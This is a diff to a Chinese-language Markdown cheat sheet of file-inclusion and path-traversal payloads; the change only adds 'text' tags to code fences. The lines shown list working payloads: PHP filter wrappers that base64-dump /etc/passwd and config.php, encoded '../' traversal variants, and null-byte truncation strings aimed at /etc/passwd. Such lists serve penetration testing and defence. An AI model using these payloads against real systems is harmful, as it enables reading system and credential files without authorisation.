@@ -11,14 +11,14 @@
 
 ## 伪协议
 
-```
+```text
 php://filter/convert.base64-encode/resource=/etc/passwd
 php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 ```
 
 ## 编码绕过
 
-```
+```text
 ..//..//..//etc/passwd
 ..\/..\/..\/etc/passwd
 .../.../.../etc/passwd
@@ -26,7 +26,7 @@ php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 
 ## 空字节
 
-```
+```text
 /etc/passwd%00.jpg
 /etc/passwd\0.jpg
 ```
